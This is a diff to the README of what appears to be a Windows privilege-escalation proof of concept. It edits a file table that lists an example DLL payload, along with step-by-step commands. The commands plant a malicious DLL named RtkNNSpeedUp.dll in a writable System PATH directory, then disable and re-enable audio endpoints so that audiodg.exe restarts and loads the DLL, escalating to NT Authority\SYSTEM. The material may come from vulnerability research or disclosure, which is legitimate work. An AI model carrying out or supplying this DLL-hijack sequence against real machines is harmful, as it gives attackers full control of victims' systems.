@@ -15,7 +15,7 @@ For a detailed technical writeup and how to escalate to NT Authority\SYSTEM see:
 | `audio_disable_debug.cpp` | Audio Device Controller source code |
 | `audio_disable_debug_x64.exe` | Precompiled x64 binary |
 | `Hijack.cpp` | Example DLL payload for privilege escalation |
-| `documentation/` | Additional technical documentation (PDF) |
+| `windows_audio_device_control.pdf` | Additional technical documentation |
 
 ## Audio Device Controller
 
@@ -69,13 +69,10 @@ PS C:\Users\mbzra\Dropbox\PC\Downloads>
 # 1. Place malicious DLL in writable System PATH
 copy payload.dll C:\WritablePath\RtkNNSpeedUp.dll
 
-# 2. List current audio devices
-audio_disable_debug_x64.exe list
-
-# 3. Disable all audio endpoints (triggers audiodg.exe termination after ~2-5 min)
+# 2. Disable all audio endpoints (triggers audiodg.exe termination after ~2-5 min)
 audio_disable_debug_x64.exe disable
 
-# 4. Re-enable audio endpoints (audiodg.exe restarts and loads DLL)
+# 3. Re-enable audio endpoints (audiodg.exe restarts and loads DLL)
 audio_disable_debug_x64.exe enable
 ```
 
